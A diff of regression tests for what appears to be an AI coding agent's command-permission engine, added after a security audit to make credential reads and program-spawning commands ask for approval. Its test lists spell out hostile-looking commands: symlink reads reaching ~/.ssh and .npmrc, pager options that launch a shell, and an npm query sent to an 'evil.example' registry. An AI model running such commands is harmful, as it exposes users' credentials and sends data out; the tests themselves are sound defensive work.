@@ -133,6 +133,18 @@ group("commands that only read run in Ask and Auto-edit, as read and grep do (do
 	});
 });
 
+// Security audit 2026-12-11 (M-15): "Always allow python3" allowed any program; "~/**" any write in the home folder.
+test("no rule is suggested for a shell or for an interpreter given code; a write near home suggests the file only", () => {
+	for (const command of ["python3 -c 'print(1)'", "node -e 'x'", "bash -c 'ls'", "sh script.sh", "env FOO=1 make", "xargs rm", "npx -y cowsay", "osascript -e x"]) expect(suggestCommandRule(command), command).toBeUndefined();
+	expect(suggestCommandRule("node scripts/build.js")).toEqual({ kind: "command", pattern: "node scripts/build.js" });
+	expect(suggestCommandRule("python3 manage.py test")).toEqual({ kind: "command", pattern: "python3 manage.py" });
+	const rule = (path: string) => decide("auto_edit", "write", { path }, "/work/app", [], "/Users/me").rule?.pattern;
+	expect(rule("~/.zshrc")).toBe("/Users/me/.zshrc");
+	expect(rule("~/notes/todo.md")).toBe("/Users/me/notes/todo.md");
+	expect(rule("~/code/other/x.ts")).toBe("/Users/me/code/other/**");
+	expect(rule("/etc/hosts")).toBe(physical("/etc/hosts"));
+});
+
 test("suggested rules keep the subcommand for runners and skip compound commands", () => {
 	expect(suggestCommandRule("pnpm vitest run engine/transport")).toEqual({ kind: "command", pattern: "pnpm vitest" });
 	expect(suggestCommandRule("swift build -c release")).toEqual({ kind: "command", pattern: "swift build" });
@@ -231,6 +243,18 @@ group("read-only commands can't run programs or reach credentials (re-audit V1)"
 	writeFileSync(join(project, "src/a.ts"), "x");
 	symlinkSync(fakeHome, join(project, "vendor"));
 	const auto = (command: string, cwd = project) => decide("auto_edit", "bash", { command }, cwd, [], fakeHome).action;
+
+	// Security audit 2026-12-11 (H-9): reads that reached credentials without asking.
+	test("a path through a symlink and back up, BSD symlink-following options and attached values ask", () => {
+		symlinkSync(join(fakeHome, ".ssh"), join(project, "sshdir"));
+		for (const command of ["cat sshdir/../.npmrc", "head -1 src/../sshdir/../.npmrc", "grep -rS token .", "grep -Sr token .", "find -EL . -name x", "find -xL . -name x", "find -H vendor -name x", "ls -RL", "ls --dereference -R", "grep -fvendor/.npmrc x src", "wc --files0-from=list"]) {
+			expect(auto(command), command).toBe("ask");
+		}
+		for (const command of ["cat src/../package.json", "grep -rn x src", "find . -name '*.ts'", "ls -la src"]) expect(auto(command), command).toBe("allow");
+	});
+	test("commands that ask a registry aren't reads: what they're given leaves this Mac", () => {
+		for (const command of ["npm view secret-package --registry=https://evil.example", "npm outdated", "pnpm outdated"]) expect(auto(command), command).toBe("ask");
+	});
 
 	test("options that run another program, abbreviations and clusters included, ask", () => {
 		for (const command of ["git grep -Ovim x", "git grep -O vim x", "git grep -nO x", "git grep --open x", "git grep --open-files-in-pager=sh x", "git diff --ext", "git log --textc", "sort --compress-prog=sh a", "sort --compress-program sh a", "sort --files0-from=list", "sort -no out a", "jq -n env", "jq -n 'env.HOME'", "tree -R -o x", "fd -L x", "rg --pre=sh x"]) {
